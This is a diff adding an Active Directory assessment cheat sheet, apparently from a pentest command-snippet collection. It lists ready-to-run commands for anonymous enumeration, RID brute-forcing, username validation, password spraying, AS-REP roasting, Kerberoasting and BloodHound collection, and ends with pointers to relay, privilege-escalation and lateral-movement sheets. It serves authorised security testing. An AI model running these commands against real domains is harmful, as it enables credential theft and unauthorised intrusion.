@@ -1,0 +1,86 @@
+% ad, enumeration, workflow
+@ vars-common
+
+; Starting point for an AD assessment. Set these once and every sheet reuses them:
+;   export domain=corp.local dc_ip=10.10.10.10 user=jdoe password='Summer2025!'
+; Source: Orange Cyberdefense AD mindmap. Related sheets: ad-coercion-relay,
+; ad-kerberos, ad-adcs, ad-acl-abuse, ad-credentials, ad-lateral,
+; ad-trusts-tickets, ad-privesc-cve.
+
+; ---- No credentials ----
+
+# find the DC and domain via SMB
+nxc smb <ip_range>
+
+# find DC via DNS SRV record
+nslookup -type=SRV _ldap._tcp.dc._msdcs.<domain> <dc_ip>
+
+# anonymous / null SMB enumeration
+enum4linux -a <dc_ip>
+
+# RID brute users from a guest/null session
+nxc smb <dc_ip> -u 'guest' -p '' --rid-brute 10000 --log rid-brute.txt
+
+# null-session user list over LDAP (if anonymous bind allowed)
+nxc ldap <dc_ip> -u '' -p '' --users
+
+# pre-created computer accounts still using the default pwd (pre2k)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M pre2k
+
+# validate usernames via Kerberos (no lockout)
+kerbrute userenum -d <domain> --dc <dc_ip> <users_file>
+
+; ---- Valid user (no password yet) ----
+
+# password policy (check before spraying)
+nxc smb <dc_ip> -u '<user>' -p '<password>' --pass-pol
+
+# spray one password across users
+nxc smb <dc_ip> -u <users_file> -p '<password>' --continue-on-success
+
+# AS-REP roast (no creds needed for pre-auth-disabled accounts)
+GetNPUsers.py '<domain>/' -usersfile <users_file> -format hashcat -outputfile asrep.txt -dc-ip <dc_ip>
+
+; ---- Valid credentials: enumerate the domain ----
+
+# BloodHound collection (map the attack paths first)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --bloodhound --collection All --dns-server <dc_ip>
+
+# users and groups
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --users --groups
+# user descriptions (passwords often hide here)
+nxc ldap <dc_ip> -u '<user>' -p '<password>' -M get-desc-users
+
+# find shares with readable/writable access
+nxc smb <ip_range> -u '<user>' -p '<password>' --shares
+
+# roast everything
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --asreproast asrep.txt --kerberoasting kerberoast.txt
+
+# find Kerberos delegation
+nxc ldap <dc_ip> -u '<user>' -p '<password>' --find-delegation
+# find vulnerable ADCS templates
+certipy find -u '<user>@<domain>' -p '<password>' -dc-ip <dc_ip> -vulnerable -stdout
+
+; ---- Alternative LDAP enumerators (not installed; install hints) ----
+
+# enum4linux-ng: modern all-in-one (pipx install enum4linux-ng)
+enum4linux-ng -A -u '<user>' -p '<password>' <dc_ip>
+
+# ldeep: dump everything to files for offline review (pipx install ldeep)
+ldeep ldap -u '<user>' -p '<password>' -d <domain> -s ldap://<dc_ip> all ldeep_out
+
+# windapsearch: quick user/group/computer pulls (git clone ropnop/windapsearch)
+python3 windapsearch.py -d <domain> --dc-ip <dc_ip> -u '<user>@<domain>' -p '<password>' --da
+
+# adidnsdump: dump AD-integrated DNS zones (pipx install adidnsdump)
+adidnsdump -u '<domain>\<user>' -p '<password>' <dc_ip> -r
+
+; ---- Where to go next (by what you found) ----
+; SMB signing off ........... ad-coercion-relay   (relay + coerce)
+; Kerberoastable/delegation . ad-kerberos
+; Vulnerable cert template .. ad-adcs
+; ACL edge in BloodHound .... ad-acl-abuse
+; Local admin on a host ..... ad-credentials, ad-lateral
+; Unpatched DC/host ......... ad-privesc-cve
+; Domain admin / trusts ..... ad-trusts-tickets
